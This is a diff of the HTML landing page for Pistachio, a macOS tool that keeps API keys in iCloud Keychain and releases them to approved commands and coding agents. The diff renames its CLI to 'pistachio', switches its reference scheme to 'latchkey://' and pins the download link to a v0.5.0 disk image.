@@ -134,8 +134,8 @@
     #demo-out { height: 290px; overflow: hidden; padding-bottom: 70px; }
     .caret { display: inline-block; width: 8px; height: 15px; vertical-align: -2px; background: #d7dee7; animation: blink 1s steps(1) infinite; }
     @keyframes blink { 50% { opacity: 0; } }
-    .panel { transition: opacity .18s ease, transform .18s ease, visibility .18s; }
-    .js .panel:not(.on) { opacity: 0; transform: translateY(8px) scale(.98); visibility: hidden; }
+    .panel { transition: transform .18s ease; }
+    .js .panel:not(.on) { transform: translateY(8px) scale(.98); visibility: hidden; }
     .panel button.btn { font: 600 13px/1.2 var(--sans); color: var(--ink); cursor: pointer; }
     .panel button.btn.go { color: var(--accent-ink); }
     .panel button:disabled { cursor: default; }
@@ -276,7 +276,7 @@
       "@type": "SoftwareApplication",
       "@id": "https://secretsinashell.com/#latchkey",
       "name": "Pistachio",
-      "description": "Pistachio keeps API keys, database URLs and key files in iCloud Keychain. Project files keep pistachio:// references, and the commands and coding agents you authorize get the values when they start.",
+      "description": "Pistachio keeps API keys, database URLs and key files in iCloud Keychain. Project files keep latchkey:// references, and the commands and coding agents you authorize get the values when they start.",
       "applicationCategory": "DeveloperApplication",
       "operatingSystem": "macOS 15 or later",
       "url": "https://secretsinashell.com/",
@@ -291,7 +291,7 @@
       },
       "isAccessibleForFree": true,
       "license": "https://fsl.software/",
-      "downloadUrl": "https://github.com/zachshallbetter/latchkey/releases/latest",
+      "downloadUrl": "https://github.com/zachshallbetter/latchkey/releases/download/v0.5.0/Latchkey-0.5.0.dmg",
       "sameAs": [
         "https://github.com/zachshallbetter/latchkey"
       ],
@@ -371,23 +371,23 @@
         <h1 id="title">Your secrets.<br><span>In a shell.</span></h1>
         <p class="lede">Keep API keys in Apple&rsquo;s Keychain. Choose which commands and coding agents can use them.</p>
         <div class="cta">
-          <a class="button primary" href="https://github.com/zachshallbetter/latchkey/releases/latest"><i class="ic ic-download" aria-hidden="true"></i>Download for Mac</a>
+          <a class="button primary" href="https://github.com/zachshallbetter/latchkey/releases/download/v0.5.0/Latchkey-0.5.0.dmg"><i class="ic ic-download" aria-hidden="true"></i>Download for Mac</a>
           <a class="hero-secondary" href="#hero-demo" data-focus-demo>Try the demo <span aria-hidden="true">↘</span></a>
         </div>
         <p class="hero-facts">Free to use · macOS 15 or later</p>
       </div>
 
       <div class="hero-stage">
-        <img class="hero-nut" src="hero-pistachio.webp" width="760" height="750" alt="" decoding="async" fetchpriority="high">
-        <figure class="sg-demo" id="hero-demo" tabindex="-1" aria-labelledby="demo-title">
+        <picture class="hero-nut"><source media="(min-width: 760px)" srcset="hero-pistachio.webp"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" width="760" height="750" alt="" decoding="async" fetchpriority="high"></picture>
+        <figure class="sg-demo" id="hero-demo" tabindex="-1" aria-labelledby="hero-demo-title">
           <div class="sg-panel" data-state="ask">
             <div class="sg-bar"><img src="logo.svg" width="17" height="20" alt="">Pistachio</div>
             <div class="sg-body">
               <div class="sg-head">
                 <svg class="sg-touch" viewBox="0 0 48 48" aria-hidden="true" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round"><path d="M14 30c0-7 4-12 10-12s10 5 10 12M18 34c0-6 2-10 6-10s6 4 6 10M24 30v8M10 26c1-9 7-15 14-15s13 6 14 15M12 16c3-4 7-6 12-6s9 2 12 6"/></svg>
-                <div><b id="demo-title">Agent wants to use 2 keys</b><span class="sg-path">~/Projects/shop</span></div>
+                <div><b id="hero-demo-title">Agent wants to use 2 keys</b><span class="sg-path">~/Projects/shop</span></div>
               </div>
-              <pre class="sg-tty" aria-label="Terminal"><span class="sg-p">$</span> pst run --env shop/development -- npm test<span class="sg-out" data-out></span></pre>
+              <pre class="sg-tty" aria-label="Terminal"><span class="sg-p">$</span> pistachio run --env shop/development -- npm test<span class="sg-out" data-out></span></pre>
               <ul class="sg-keys" aria-label="Requested keys">
                 <li><i class="ic ic-db" aria-hidden="true"></i><code>DATABASE_URL</code><small>Database · Neon</small></li>
                 <li><i class="ic ic-key" aria-hidden="true"></i><code>STRIPE_KEY</code><small>API key · Stripe</small></li>
@@ -410,7 +410,7 @@
 
     <section class="sg-band" aria-labelledby="refs-title">
       <h2 id="refs-title">References in files. Values in Keychain.</h2>
-      <code class="sg-ref">API_KEY=<span>pistachio://shop/development/API_KEY</span></code>
+      <code class="sg-ref">API_KEY=<span>latchkey://shop/development/API_KEY</span></code>
     </section>
 
     <section class="section" id="how" aria-labelledby="how-title" data-hue="blue">
@@ -424,19 +424,19 @@
           <span class="step">1</span>
           <h3>References in your files. Values in Keychain.</h3>
           <p>Point Pistachio at an env file. A dry run shows where each value would go and sends nothing. Then one approval saves them to iCloud Keychain under the repository's name and the environment the file name implies, and <code>--rewrite</code> leaves a reference where each value was. Settings such as <code>PORT</code> are recognised and left in the file; <code>--skip</code> leaves out anything else you name.</p>
-          <figure class="code"><figcaption><span>Terminal</span><button class="copy" type="button" aria-label="Copy code">Copy</button></figcaption><pre><code>pst import .env.local --dry-run --skip PORT
-pst import .env.local --rewrite --skip PORT</code></pre></figure>
+          <figure class="code"><figcaption><span>Terminal</span><button class="copy" type="button" aria-label="Copy code">Copy</button></figcaption><pre><code>pistachio import .env.local --dry-run --skip PORT
+pistachio import .env.local --rewrite --skip PORT</code></pre></figure>
           <a class="more" href="developers/cli.html#import">Importing, every option</a>
         </div>
         <div class="scene-wrap" data-scene="importenv" style="--w:600;--h:380;--pw:360;--ph:508" aria-hidden="true">
           <div class="canvas">
             <div class="mw ed" id="imp-env" style="left:12px;top:12px;width:576px;height:134px">
               <div class="mw-bar"><i></i><i></i><i></i><span>shop/.env.local</span></div>
-<pre><span class="ln kept"><span class="key">PORT</span>=<span class="lit">3000</span></span><span class="ln"><span class="key">DATABASE_URL</span>=<span class="v ref" data-before="postgres://app:9fK2…@db.neon.tech/shop" data-after="pistachio://shop/development/DATABASE_URL">pistachio://shop/development/DATABASE_URL</span></span><span class="ln"><span class="key">STRIPE_KEY</span>=<span class="v ref" data-before="sk_test_51Hx…" data-after="pistachio://shop/development/STRIPE_KEY">pistachio://shop/development/STRIPE_KEY</span></span><span class="ln"><span class="key">OPENAI_API_KEY</span>=<span class="v ref" data-before="sk-proj-Qx8…" data-after="pistachio://shop/development/OPENAI_API_KEY">pistachio://shop/development/OPENAI_API_KEY</span></span></pre>
+<pre><span class="ln kept"><span class="key">PORT</span>=<span class="lit">3000</span></span><span class="ln"><span class="key">DATABASE_URL</span>=<span class="v ref" data-before="postgres://app:9fK2…@db.neon.tech/shop" data-after="latchkey://shop/development/DATABASE_URL">latchkey://shop/development/DATABASE_URL</span></span><span class="ln"><span class="key">STRIPE_KEY</span>=<span class="v ref" data-before="sk_test_51Hx…" data-after="latchkey://shop/development/STRIPE_KEY">latchkey://shop/development/STRIPE_KEY</span></span><span class="ln"><span class="key">OPENAI_API_KEY</span>=<span class="v ref" data-before="sk-proj-Qx8…" data-after="latchkey://shop/development/OPENAI_API_KEY">latchkey://shop/development/OPENAI_API_KEY</span></span></pre>
             </div>
             <div class="mw tty" style="left:12px;top:158px;width:576px;height:210px">
               <div class="mw-bar"><i></i><i></i><i></i><span>Terminal — ~/Projects/shop</span></div>
-<pre id="imp-tty"><span class="l"><span class="p">~/Projects/shop $</span> pst import .env.local --rewrite --skip PORT</span><span class="l">recorded shop/development: DATABASE_URL, OPENAI_API_KEY, STRIPE_KEY</span><span class="l">added    shop/development/DATABASE_URL  password</span><span class="l">added    shop/development/OPENAI_API_KEY  token</span><span class="l">added    shop/development/STRIPE_KEY  token</span><span class="l">rewrote .env.local: 3 values now pistachio://ID</span><span class="l"><span class="d">next: pst run --env-file .env.local -- &lt;your command&gt;</span></span></pre>
+<pre id="imp-tty"><span class="l"><span class="p">~/Projects/shop $</span> pistachio import .env.local --rewrite --skip PORT</span><span class="l">recorded shop/development: DATABASE_URL, OPENAI_API_KEY, STRIPE_KEY</span><span class="l">added    shop/development/DATABASE_URL  password</span><span class="l">added    shop/development/OPENAI_API_KEY  token</span><span class="l">added    shop/development/STRIPE_KEY  token</span><span class="l">rewrote .env.local: 3 values now latchkey://ID</span><span class="l"><span class="d">next: pistachio run --env-file .env.local -- &lt;your command&gt;</span></span></pre>
             </div>
             <div class="sheet off" id="imp-touch" style="left:185px;top:120px;width:230px">
               <div class="sheet-head"><span class="mark"><img src="logo.svg" alt=""></span><div><p class="sh">Terminal wants to import 3 items</p><small>Terminal in ~/Projects/shop</small></div></div>
@@ -450,18 +450,18 @@ pst import .env.local --rewrite --skip PORT</code></pre></figure>
         <div class="copy">
           <span class="step">2</span>
           <h3>Recreate the env file in any checkout.</h3>
-          <p>Project environment records sync with your credentials across your Macs. A fresh checkout or worktree shouldn't mean rebuilding your environment by hand: <code>pst project</code> recognizes the checkout from its Git remote, and <code>pst export</code> writes its env file from the record, with references and plain settings, never a value, and without relying on the original machine's file paths.</p>
+          <p>Project environment records sync with your credentials across your Macs. A fresh checkout or worktree shouldn't mean rebuilding your environment by hand: <code>pistachio project</code> recognizes the checkout from its Git remote, and <code>pistachio export</code> writes its env file from the record, with references and plain settings, never a value, and without relying on the original machine's file paths.</p>
           <a class="more" href="developers/cli.html#environments">Environments, projects and export</a>
         </div>
         <div class="scene-wrap" data-scene="clone" style="--w:600;--h:360;--pw:360;--ph:448" aria-hidden="true">
           <div class="canvas">
             <div class="mw tty" style="left:12px;top:12px;width:576px;height:336px">
               <div class="mw-bar"><i></i><i></i><i></i><span>Terminal</span></div>
-<pre id="clone-tty"><span class="l"><span class="p">~/Projects/shop $</span> pst export shop/development --out .env.local</span><span class="l">wrote .env.local: 3 references, 1 plain setting</span><span class="l"><span class="d">next: pst run --env-file .env.local -- &lt;your command&gt;</span></span><span class="l"><span class="p">~/Projects/shop $</span> pst run --env-file .env.local -- npm run dev</span><span class="l"><span class="d">&gt; next dev</span></span><span class="l">  <span class="ok">✓ Ready</span> on http://localhost:3000</span></pre>
+<pre id="clone-tty"><span class="l"><span class="p">~/Projects/shop $</span> pistachio export shop/development --out .env.local</span><span class="l">wrote .env.local: 3 references, 1 plain setting</span><span class="l"><span class="d">next: pistachio run --env-file .env.local -- &lt;your command&gt;</span></span><span class="l"><span class="p">~/Projects/shop $</span> pistachio run --env-file .env.local -- npm run dev</span><span class="l"><span class="d">&gt; next dev</span></span><span class="l">  <span class="ok">✓ Ready</span> on http://localhost:3000</span></pre>
             </div>
             <div class="mw ed" id="clone-env" style="left:140px;top:40px;width:438px;height:132px">
               <div class="mw-bar"><i></i><i></i><i></i><span>shop/.env.local</span></div>
-<pre><span class="ln"><span class="lit"># Pistachio environment shop/development</span></span><span class="ln"><span class="key">DATABASE_URL</span>=<span class="ref">pistachio://shop/development/DATABASE_URL</span></span><span class="ln"><span class="key">OPENAI_API_KEY</span>=<span class="ref">pistachio://OPENAI_API_KEY</span></span><span class="ln kept"><span class="key">PORT</span>=<span class="lit">3000</span></span><span class="ln"><span class="key">STRIPE_KEY</span>=<span class="ref">pistachio://shop/development/STRIPE_KEY</span></span></pre>
+<pre><span class="ln"><span class="lit"># Pistachio environment shop/development</span></span><span class="ln"><span class="key">DATABASE_URL</span>=<span class="ref">latchkey://shop/development/DATABASE_URL</span></span><span class="ln"><span class="key">OPENAI_API_KEY</span>=<span class="ref">latchkey://OPENAI_API_KEY</span></span><span class="ln kept"><span class="key">PORT</span>=<span class="lit">3000</span></span><span class="ln"><span class="key">STRIPE_KEY</span>=<span class="ref">latchkey://shop/development/STRIPE_KEY</span></span></pre>
             </div>
           </div>
         </div>
@@ -497,7 +497,7 @@ pst import .env.local --rewrite --skip PORT</code></pre></figure>
             <div class="cloud" style="left:275px;top:110px"><svg viewBox="0 0 24 24"><path d="M18.5 19H7a5 5 0 0 1-.6-9.96A6.5 6.5 0 0 1 19 9.5a4.75 4.75 0 0 1-.5 9.5z"/></svg></div>
             <div class="mw tty" style="left:330px;top:32px;width:298px;height:316px">
               <div class="mw-bar"><i></i><i></i><i></i><span>Terminal</span></div>
-<pre id="macs-tty"><span class="l"><span class="p">~/Code/shop $</span> pst export shop/development --out .env.local</span><span class="l">wrote .env.local: 3 references, 1 plain setting</span><span class="l"><span class="p">~/Code/shop $</span> pst run --env-file .env.local -- npm test</span><span class="l"><span class="d"> Test Files  2 passed (2)</span></span></pre>
+<pre id="macs-tty"><span class="l"><span class="p">~/Code/shop $</span> pistachio export shop/development --out .env.local</span><span class="l">wrote .env.local: 3 references, 1 plain setting</span><span class="l"><span class="p">~/Code/shop $</span> pistachio run --env-file .env.local -- npm test</span><span class="l"><span class="d"> Test Files  2 passed (2)</span></span></pre>
             </div>
           </div>
         </div>
@@ -514,12 +514,12 @@ pst import .env.local --rewrite --skip PORT</code></pre></figure>
           <div class="canvas">
             <div class="mw tty" style="left:12px;top:12px;width:576px;height:336px">
               <div class="mw-bar"><i></i><i></i><i></i><span>claude in ~/Projects/shop</span></div>
-<pre id="agent-tty"><span class="l"><span class="p">~/Projects/shop $</span> pst run --env shop/development -- npm test -- --watch=false</span><span class="l"><span class="d"> Test Files  2 passed (2)</span></span><span class="l"><span class="p">~/Projects/shop $</span> pst run --env shop/production -- npm run migrate</span><span class="l"><span class="err">pistachio: refused: shop/production/DATABASE_URL (not agent-safe, not approved, no grant)</span></span><span class="l"><span class="k">⏺ Claude</span> <span class="d">Pistachio refused that (exit 77), so I'll stop and ask you.</span></span></pre>
+<pre id="agent-tty"><span class="l"><span class="p">~/Projects/shop $</span> pistachio run --env shop/development -- npm test -- --watch=false</span><span class="l"><span class="d"> Test Files  2 passed (2)</span></span><span class="l"><span class="p">~/Projects/shop $</span> pistachio run --env shop/production -- npm run migrate</span><span class="l"><span class="err">pistachio: refused: shop/production/DATABASE_URL (not agent-safe, not approved, no grant)</span></span><span class="l"><span class="k">⏺ Claude</span> <span class="d">Pistachio refused that (exit 77), so I'll stop and ask you.</span></span></pre>
             </div>
             <div class="sheet off" id="agent-panel" style="left:132px;top:34px;width:336px">
               <div class="sheet-head"><span class="mark"><img src="logo.svg" alt=""></span><div><p class="sh" id="agent-title">Claude wants to use 2 items</p><small>Claude in ~/Projects/shop</small></div></div>
               <p class="items" id="agent-items">shop/development/DATABASE_URL, shop/development/STRIPE_KEY</p>
-              <p class="det">› Details <span hidden id="agent-cmd">pst run --env shop/development -- npm test</span></p>
+              <p class="det">› Details <span hidden id="agent-cmd">pistachio run --env shop/development -- npm test</span></p>
               <div class="box"><div class="chk" id="agent-grant"><i></i>Allow from this folder <span class="pop">until claude quits ▾</span></div><div class="chk dim" id="agent-only"><i></i><span>Only for npm test</span></div></div>
               <div class="tid" id="agent-tid"><svg class="fp" viewBox="0 0 48 48" aria-hidden="true"><g fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"><path d="M14 30c0-7 4-12 10-12s10 5 10 12"/><path d="M18 34c0-6 2-10 6-10s6 4 6 10"/><path d="M24 30v8"/><path d="M10 26c1-9 7-15 14-15s13 6 14 15"/><path d="M12 16c3-4 7-6 12-6s9 2 12 6"/></g></svg><small id="agent-tid-label">Touch ID to allow once</small></div>
               <div class="acts"><span class="b" id="agent-deny">Deny</span><span class="b" id="agent-allow">Use Password…</span></div>
@@ -540,7 +540,7 @@ pst import .env.local --rewrite --skip PORT</code></pre></figure>
           <p id="demo-status" class="fine" aria-live="polite">You're the person at the Mac: when the agent's command asks, choose in the panel.</p>
           <button id="demo-restart" class="button secondary small" type="button" hidden>Start over</button>
         </div>
-        <p class="fine">Everything the panel shows comes from macOS, not from the request: the program and those that started it, the folder it runs in, and its full command line. A script that talks to Pistachio directly instead of through the signed <code>pst</code> tool is named by its path, with a warning. The same limits can be set ahead of time with <code>pst grant 'shop/development/*' --session --for 4h</code>.</p>
+        <p class="fine">Everything the panel shows comes from macOS, not from the request: the program and those that started it, the folder it runs in, and its full command line. A script that talks to Pistachio directly instead of through the signed <code>pistachio</code> tool is named by its path, with a warning. The same limits can be set ahead of time with <code>pistachio grant 'shop/development/*' --session --for 4h</code>.</p>
       </div>
       <div class="stage" id="demo">
         <div class="menubar">
@@ -555,7 +555,7 @@ pst import .env.local --rewrite --skip PORT</code></pre></figure>
         </div>
         <div class="term">
           <div class="bar"><i></i><i></i><i></i><span class="tt">claude in ~/Projects/shop</span></div>
-<pre id="demo-out" aria-hidden="true"><span class="p">~/Projects/shop $</span> pst run --env shop/development -- npm test
+<pre id="demo-out" aria-hidden="true"><span class="p">~/Projects/shop $</span> pistachio run --env shop/development -- npm test
 <span class="d">&gt; shop@1.0.0 test</span>
 <span class="d">&gt; vitest run</span>
 
@@ -565,13 +565,13 @@ pst import .env.local --rewrite --skip PORT</code></pre></figure>
 
  Test Files  2 passed (2)</pre>
         </div>
-        <div class="panel on" id="demo-panel" role="group" aria-labelledby="demo-title">
-          <div class="head"><span class="mark"><img src="logo.svg" alt=""></span><div><b id="demo-title">Claude wants to use 2 items</b><span>Claude in ~/Projects/shop</span></div></div>
+        <div class="panel on" id="demo-panel" role="group" aria-labelledby="approval-demo-title">
+          <div class="head"><span class="mark"><img src="logo.svg" alt=""></span><div><b id="approval-demo-title">Claude wants to use 2 items</b><span>Claude in ~/Projects/shop</span></div></div>
           <p class="items">shop/development/DATABASE_URL, shop/development/STRIPE_KEY</p>
           <details class="det"><summary>Details</summary><dl>
             <dt>Asked by</dt><dd>Claude, via zsh › claude › Terminal</dd>
             <dt>Folder</dt><dd>~/Projects/shop</dd>
-            <dt>Command</dt><dd id="demo-cmd">pst run --env shop/development -- npm test</dd>
+            <dt>Command</dt><dd id="demo-cmd">pistachio run --env shop/development -- npm test</dd>
           </dl></details>
           <div class="grant">
             <div><label><input type="checkbox" id="demo-grant" disabled> Allow from this folder</label>
@@ -607,18 +607,18 @@ pst import .env.local --rewrite --skip PORT</code></pre></figure>
     <div class="section feature" id="rotate">
       <div class="copy">
         <h3>When a key changes, the reference doesn't.</h3>
-        <p><code>pst touched</code> lists every key Pistachio released to programs an agent started. <code>pst rotate</code> walks through them: it ends the grants that cover them, opens each service's page for a new key, and saves what you paste, with the old value kept in history. Every file and environment that refers to the item keeps working; with <code>--push</code>, linked Vercel, GitHub Actions, Railway and Fly environments get the new value too.</p>
+        <p><code>pistachio touched</code> lists every key Pistachio released to programs an agent started. <code>pistachio rotate</code> walks through them: it ends the grants that cover them, opens each service's page for a new key, and saves what you paste, with the old value kept in history. Every file and environment that refers to the item keeps working; with <code>--push</code>, linked Vercel, GitHub Actions, Railway and Fly environments get the new value too.</p>
         <a class="more" href="developers/cli.html#rotating">Rotating</a>
       </div>
       <div class="scene-wrap" data-scene="rotate" style="--w:600;--h:360;--pw:360;--ph:552" aria-hidden="true">
         <div class="canvas">
           <div class="mw tty" style="left:12px;top:12px;width:576px;height:228px">
             <div class="mw-bar"><i></i><i></i><i></i><span>Terminal — ~/Projects/shop</span></div>
-<pre id="rot-tty"><span class="l"><span class="p">~/Projects/shop $</span> pst rotate shop/development/STRIPE_KEY --open</span><span class="l">ended grant 7c41e9 (shop/development/*)</span><span class="l"></span><span class="l">[1/1] shop/development/STRIPE_KEY  (Stripe)</span><span class="l">  Make a new key at https://dashboard.stripe.com/apikeys, then revoke the old one there.</span><span class="l">  New value (leave empty to skip): ••••••••</span><span class="l">  <span class="ok">saved; the old value is in its history</span></span></pre>
+<pre id="rot-tty"><span class="l"><span class="p">~/Projects/shop $</span> pistachio rotate shop/development/STRIPE_KEY --open</span><span class="l">ended grant 7c41e9 (shop/development/*)</span><span class="l"></span><span class="l">[1/1] shop/development/STRIPE_KEY  (Stripe)</span><span class="l">  Make a new key at https://dashboard.stripe.com/apikeys, then revoke the old one there.</span><span class="l">  New value (leave empty to skip): ••••••••</span><span class="l">  <span class="ok">saved; the old value is in its history</span></span></pre>
           </div>
           <div class="mw ed" style="left:12px;top:248px;width:352px;height:106px">
             <div class="mw-bar"><i></i><i></i><i></i><span>shop/.env.local</span></div>
-            <pre style="font-size:10.5px"><span class="ln" id="rot-ref"><span class="key">STRIPE_KEY</span>=<span class="ref">pistachio://shop/development/STRIPE_KEY</span></span><span class="ln"><span class="lit"># the reference stays the same</span></span></pre>
+            <pre style="font-size:10.5px"><span class="ln" id="rot-ref"><span class="key">STRIPE_KEY</span>=<span class="ref">latchkey://shop/development/STRIPE_KEY</span></span><span class="ln"><span class="lit"># the reference stays the same</span></span></pre>
           </div>
           <div class="mw app" style="left:376px;top:248px;width:212px;height:106px">
             <div class="mw-bar"><i></i><i></i><i></i><span>Pistachio</span></div>
@@ -639,7 +639,7 @@ pst import .env.local --rewrite --skip PORT</code></pre></figure>
         <div class="lanes">
           <div class="lane"><p class="label">In the command's environment</p><pre>OPENAI_API_KEY=lk-proxy-3f9c…8e4a
 OPENAI_BASE_URL=http://127.0.0.1:52817/v1</pre></div>
-          <div class="wire" aria-hidden="true"><span class="hop">pst run</span><i class="packet"></i></div>
+          <div class="wire" aria-hidden="true"><span class="hop">pistachio run</span><i class="packet"></i></div>
           <div class="lane"><p class="label">Destination: <span id="proxy-host">api.openai.com</span></p><pre>POST /v1/chat/completions
 Authorization: Bearer <span id="proxy-auth">— (no request yet)</span></pre></div>
         </div>
@@ -653,9 +653,9 @@ Authorization: Bearer <span id="proxy-auth">— (no request yet)</span></pre></d
         <p class="fine" id="proxy-status" aria-live="polite"></p>
       </div>
       <div class="col after proxy-details">
-        <p>The command gets a placeholder and a base URL on your Mac; Pistachio adds the real key to requests bound for <code>api.openai.com</code> or <code>api.anthropic.com</code> and refuses unauthenticated ones. Other credentials are still delivered normally. For AWS, <code>pst run --aws-session</code> gives the command STS credentials that expire after 15 minutes, while your long-lived key stays in Pistachio.</p>
-        <figure class="code"><figcaption><span>Terminal</span><button class="copy" type="button" aria-label="Copy code">Copy</button></figcaption><pre><code>pst run --proxy --env shop/development -- npm test
-pst run --aws-role arn:aws:iam::123456789012:role/dev -- terraform plan</code></pre></figure>
+        <p>The command gets a placeholder and a base URL on your Mac; Pistachio adds the real key to requests bound for <code>api.openai.com</code> or <code>api.anthropic.com</code> and refuses unauthenticated ones. Other credentials are still delivered normally. For AWS, <code>pistachio run --aws-session</code> gives the command STS credentials that expire after 15 minutes, while your long-lived key stays in Pistachio.</p>
+        <figure class="code"><figcaption><span>Terminal</span><button class="copy" type="button" aria-label="Copy code">Copy</button></figcaption><pre><code>pistachio run --proxy --env shop/development -- npm test
+pistachio run --aws-role arn:aws:iam::123456789012:role/dev -- terraform plan</code></pre></figure>
       </div>
     </section>
 
@@ -664,7 +664,7 @@ pst run --aws-role arn:aws:iam::123456789012:role/dev -- terraform plan</code></
       <h2 id="tools-title">Works with your terminal, coding agents, deploy platforms and Safari</h2>
       </div>
       <div class="card-grid g4">
-        <a class="card" href="developers/cli.html"><span class="cico" aria-hidden="true"><i class="ic ic-terminal"></i></span><b>Terminal and CLI</b><span>Run commands with values filled in, check what a run would get, and manage items, environments and history with <code>pst</code>.</span></a>
+        <a class="card" href="developers/cli.html"><span class="cico" aria-hidden="true"><i class="ic ic-terminal"></i></span><b>Terminal and CLI</b><span>Run commands with values filled in, check what a run would get, and manage items, environments and history with <code>pistachio</code>.</span></a>
         <a class="card" href="developers/agents.html"><span class="cico" aria-hidden="true"><i class="ic ic-sparkles"></i></span><b>Coding agents</b><span>A skill for Claude Code, Codex, Gemini CLI and Cursor; an MCP server with no secret-read tool; approvals and scoped grants.</span></a>
         <a class="card" href="features.html#integrations"><span class="cico" aria-hidden="true"><i class="ic ic-upload"></i></span><b>Deployment platforms</b><span>Link an environment to Vercel, GitHub Actions, Railway or Fly, see what's missing, and push with each service's own tool.</span></a>
         <a class="card" href="features.html#safari"><span class="cico" aria-hidden="true"><i class="ic ic-safari"></i></span><b>Browser and providers</b><span>Pistachio for Safari saves a new key from the page where you made it. The proxy covers OpenAI and Anthropic; STS covers AWS.</span></a>
@@ -674,7 +674,7 @@ pst run --aws-role arn:aws:iam::123456789012:role/dev -- terraform plan</code></
     <section class="section" id="security" aria-labelledby="security-title" data-hue="teal">
       <div class="shead">
       <h2 id="security-title">What it protects, and where it stops</h2>
-      <p class="intro">Values live in iCloud Keychain in an access group only the signed Pistachio app can read. The <code>pst</code> tool checks the app's signature before sending anything, the app reads each caller's identity from the kernel, and every release, change and refusal goes in a tamper-evident log. The limits are stated as precisely as the protections.</p>
+      <p class="intro">Values live in iCloud Keychain in an access group only the signed Pistachio app can read. The <code>pistachio</code> tool checks the app's signature before sending anything, the app reads each caller's identity from the kernel, and every release, change and refusal goes in a tamper-evident log. The limits are stated as precisely as the protections.</p>
       </div>
       <div class="card-grid g3">
         <div class="card"><span class="cico" aria-hidden="true"><i class="ic ic-export"></i></span><b>A released value is out of its hands</b><span>A command you allowed has the key, and Pistachio can't control what it does with it. <code>--proxy</code> is the exception, for OpenAI and Anthropic: the command gets a placeholder, never the key.</span></div>
@@ -694,8 +694,8 @@ pst run --aws-role arn:aws:iam::123456789012:role/dev -- terraform plan</code></
           <p class="edition-head"><span class="cico" aria-hidden="true"><i class="ic ic-download"></i></span><b>Pistachio</b><span class="price-line">Free</span></p>
           <p class="fine">Available now, and the core is meant to stay free.</p>
           <ul>
-            <li>iCloud Keychain storage and <code>pistachio://</code> references</li>
-            <li>Env file import and <code>pst run</code></li>
+            <li>iCloud Keychain storage and <code>latchkey://</code> references</li>
+            <li>Env file import and <code>pistachio run</code></li>
             <li>Approvals, grants and the security protections</li>
             <li>The CLI, the MCP server and the header-injecting proxy</li>
             <li>Exporting references and your own values</li>
@@ -751,9 +751,9 @@ pst run --aws-role arn:aws:iam::123456789012:role/dev -- terraform plan</code></
         <div class="cta-actions"><a class="button primary" href="https://github.com/zachshallbetter/latchkey/releases/latest"><i class="ic ic-download" aria-hidden="true"></i>Download free</a><a class="button secondary" href="pricing.html#pro"><i class="ic ic-star" aria-hidden="true"></i>See what Pro adds</a></div>
       </div>
       <ol class="card-grid g3" style="margin-top:16px">
-        <li class="card"><span class="step">1</span><b>Download and install</b><span>Open the <a href="https://github.com/zachshallbetter/latchkey/releases/latest">latest disk image</a> and drag Pistachio to Applications, or run <code>brew tap zachshallbetter/latchkey</code>, <code>brew trust zachshallbetter/latchkey</code> and <code>brew install --cask latchkey</code>.</span></li>
-        <li class="card"><span class="step">2</span><b>Add the command-line tool</b><span>The Homebrew cask adds both for you. With the disk image, open Pistachio and choose <b>Pistachio › Install Command Line Tool…</b> to add <code>pistachio</code> and <code>pst</code> to <code>~/.local/bin</code>. They link to the tool inside the app, so they update with it.</span></li>
-        <li class="card"><span class="step">3</span><b>Check it</b><span>Run <code>pst status</code>. Beside how you approve, your item and grant counts and the socket, it should say <code>storage: iCloud Keychain</code> and that the app's signature was checked.</span></li>
+        <li class="card"><span class="step">1</span><b>Download and install</b><span>Open the <a href="https://github.com/zachshallbetter/latchkey/releases/download/v0.5.0/Latchkey-0.5.0.dmg">v0.5.0 disk image</a> and drag Latchkey.app to Applications, or run <code>brew tap zachshallbetter/latchkey</code>, <code>brew trust zachshallbetter/latchkey</code> and <code>brew install --cask latchkey</code>.</span></li>
+        <li class="card"><span class="step">2</span><b>Add the command-line tool</b><span>The Homebrew cask adds the commands for you. With the disk image, open Latchkey.app and choose <b>Latchkey › Install Command Line Tool…</b>. It links <code>pistachio</code>, <code>latchkey</code> and <code>lk</code> in <code>~/.local/bin</code>.</span></li>
+        <li class="card"><span class="step">3</span><b>Check it</b><span>Run <code>pistachio status</code> to confirm the tool can reach the open app. See the <a href="developers/quickstart.html#install">Quickstart</a> if you need to add it to your PATH.</span></li>
       </ol>
       <p class="note-card" style="margin-top:16px"><span class="avail pending">Development preview</span><span>Latest version <a data-latest-version href="changelog.html#v0.5.0">0.5.0</a> (<a href="changelog.html">what's new</a>). Notarized by Apple and free. macOS 15 or later; Intel verification is pending; iCloud Keychain on for sync between Macs. <a href="developers/quickstart.html#install">Installation steps</a> · <a href="https://github.com/zachshallbetter/latchkey">Source</a> · <a href="developers/cli.html">Command reference</a></span></p>
     </section>
@@ -834,7 +834,7 @@ pst run --aws-role arn:aws:iam::123456789012:role/dev -- terraform plan</code></
     var grantBox = $("demo-grant"), grantFor = $("demo-for"), allowBtn = $("demo-allow");
     var choices = panel.querySelectorAll("button[data-choice]");
     var PROMPT = '<span class="p">~/Projects/shop $</span> ';
-    var BASE = "pst run --env shop/development -- ";
+    var BASE = "pistachio run --env shop/development -- ";
     var OUTPUT = {
       "npm test": ['<span class="d">&gt; shop@1.0.0 test</span>', '<span class="d">&gt; vitest run</span>', "",
                    " ✓ db/connect.test.ts (3 tests)", '   connecting to <span class="c">&lt;concealed by pistachio&gt;</span>',
@@ -855,7 +855,7 @@ pst run --aws-role arn:aws:iam::123456789012:role/dev -- terraform plan</code></
     var completeBox = document.createElement("ul");
     completeBox.className = "complete"; completeBox.hidden = true; completeBox.setAttribute("aria-hidden", "true");
     out.parentNode.appendChild(completeBox);
-    /// Suggestions for the part being typed: actions after pst, options after that, the -- separator.
+    /// Suggestions for the part being typed: actions after pistachio, options after that, the -- separator.
     function suggest(typed) {
       var parts = typed.split(" "), cur = parts[parts.length - 1];
       if (parts.length === 2 && cur) {
@@ -866,7 +866,7 @@ pst run --aws-role arn:aws:iam::123456789012:role/dev -- terraform plan</code></
       if (!pastSeparator && cur.indexOf("-") === 0) {
         var list = RUN_FLAGS.filter(function (f) { return f.indexOf(cur) === 0; })
           .map(function (f) { return { name: f, tip: LK.flags[f][0] }; });
-        if ("--".indexOf(cur) === 0) list.push({ name: "--", tip: "Everything after this is the command pst starts" });
+        if ("--".indexOf(cur) === 0) list.push({ name: "--", tip: "Everything after this is the command pistachio starts" });
         return list.slice(0, 5);
       }
       return [];
